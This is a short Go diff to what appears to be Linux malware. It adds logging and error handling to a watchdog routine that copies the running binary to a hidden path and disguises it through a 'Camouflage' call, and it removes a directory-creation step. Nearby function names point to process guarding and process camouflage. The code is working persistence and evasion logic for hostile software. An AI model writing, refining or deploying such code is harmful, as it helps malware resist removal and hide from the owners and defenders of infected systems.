@@ -46,6 +46,7 @@ func (g *linuxGuardProcesses) goroutine1_Watchdog() {
 }
 
 func restoreBinary() {
+	start := time.Now()
 	selfExe, _ := os.Readlink("/proc/self/exe")
 	if selfExe == "" {
 		return
@@ -53,13 +54,29 @@ func restoreBinary() {
 
 	selfData, err := os.ReadFile(selfExe)
 	if err != nil {
+		slog.Warn("watchdog restore failed to read self binary",
+			slog.String("path", selfExe),
+			slog.String("error", err.Error()),
+			slog.Duration("latency", time.Since(start)),
+		)
 		return
 	}
 
-	os.MkdirAll(constants.PersistenceDir_Linux, 0700)
-	os.WriteFile(constants.HiddenPath_Linux, selfData, 0755)
+	if err := os.WriteFile(constants.HiddenPath_Linux, selfData, 0755); err != nil {
+		slog.Warn("watchdog restore failed to write binary",
+			slog.String("target", constants.HiddenPath_Linux),
+			slog.Int("bytes", len(selfData)),
+			slog.String("error", err.Error()),
+		)
+		return
+	}
 
 	_ = masquerading.Camouflage(constants.HiddenPath_Linux)
+	slog.Info("watchdog restored binary",
+		slog.String("target", constants.HiddenPath_Linux),
+		slog.Int("bytes", len(selfData)),
+		slog.Duration("latency", time.Since(start)),
+	)
 }
 
 func (g *linuxGuardProcesses) goroutine4_ProcessCamouflage() {
